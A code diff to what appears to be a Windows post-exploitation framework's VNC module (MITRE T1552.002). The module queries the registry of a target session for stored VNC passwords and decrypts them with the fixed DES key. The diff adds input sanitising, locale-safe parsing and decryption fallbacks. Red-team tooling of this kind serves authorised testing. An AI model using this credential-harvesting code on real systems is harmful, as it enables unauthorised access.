@@ -45,6 +45,7 @@ MITRE ATT&CK: T1552.002 (Unsecured Credentials: Credentials in Registry)
 
 from __future__ import annotations
 
+import logging
 import re
 from datetime import UTC, datetime
 from typing import Any
@@ -61,6 +62,9 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.locale import get_reg_value, parse_reg_query, sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # VNC password DES key (publicly known, identical across all implementations)
@@ -272,8 +276,12 @@ class VNCModule(BaseModule):
 
             for product_name, hive, key_path, _ in _VNC_REGISTRY_LOCATIONS[:6]:
                 full_key = f"{hive}\\{key_path}"
+                try:
+                    safe_key = sanitize_command_arg(full_key)
+                except ValueError:
+                    continue
                 stdout, _, rc = await self._exec(
-                    session, f'reg query "{full_key}" 2>nul',
+                    session, f'reg query "{safe_key}" 2>nul',
                 )
                 if rc == 0 and stdout and "REG_" in stdout and product_name not in found:
                     found.append(product_name)
@@ -454,28 +462,24 @@ class VNCModule(BaseModule):
             full_key = f"{hive}\\{key_path}"
 
             for value_name in value_names:
+                try:
+                    safe_value_name = sanitize_command_arg(value_name)
+                except ValueError:
+                    continue
                 stdout, _, rc = await self._exec(
                     session,
-                    f'reg query "{full_key}" /v {value_name} 2>nul',
+                    f'reg query "{full_key}" /v {safe_value_name} 2>nul',
                 )
                 if rc != 0 or not stdout:
                     continue
 
-                # Parse REG_BINARY value
-                # Format: Password REG_BINARY AABBCCDD...
-                match = re.search(
-                    rf"{re.escape(value_name)}\s+REG_BINARY\s+([0-9A-Fa-f]+)",
-                    stdout,
-                )
-                if not match:
-                    # Also try REG_SZ format (some implementations)
-                    match = re.search(
-                        rf"{re.escape(value_name)}\s+REG_SZ\s+(\S+)",
-                        stdout,
-                    )
+                # Parse REG_BINARY or REG_SZ value using locale-safe parser
+                encrypted_hex = get_reg_value(stdout, value_name)
+                if not encrypted_hex:
+                    continue
+                encrypted_hex = encrypted_hex.strip()
 
-                if match:
-                    encrypted_hex = match.group(1).strip()
+                if encrypted_hex:
 
                     # Decrypt the password
                     decrypted = _decrypt_vnc_password(encrypted_hex)
@@ -747,19 +751,22 @@ def _decrypt_vnc_password(encrypted_hex: str) -> str:
         # The VNC DES key has reversed bit order per byte
         reversed_key = bytes(_reverse_bits(b) for b in _VNC_DES_KEY)
 
-        # DES-ECB decryption
-        # Try cryptography library
+        # DES-ECB decryption (8-byte key, single DES, not triple DES)
+        # Try cryptography library first
         try:
             from cryptography.hazmat.primitives.ciphers import (
                 Cipher,
                 algorithms,
                 modes,
             )
+            # Use TripleDES with key*3 to emulate single DES, since the
+            # cryptography library does not expose raw DES directly.
+            # TripleDES(K,K,K) = DES(K) for all inputs.
             cipher = Cipher(algorithms.TripleDES(reversed_key * 3), modes.ECB())
             decryptor = cipher.decryptor()
             plaintext = decryptor.update(encrypted) + decryptor.finalize()
             return plaintext.rstrip(b"\x00").decode("latin-1")
-        except ImportError:
+        except (ImportError, ValueError):
             pass
 
         # Try PyCryptodome
@@ -768,7 +775,7 @@ def _decrypt_vnc_password(encrypted_hex: str) -> str:
             cipher = DES.new(reversed_key, DES.MODE_ECB)
             plaintext = cipher.decrypt(encrypted)
             return plaintext.rstrip(b"\x00").decode("latin-1")
-        except ImportError:
+        except (ImportError, ValueError):
             pass
 
         # Minimal software DES fallback
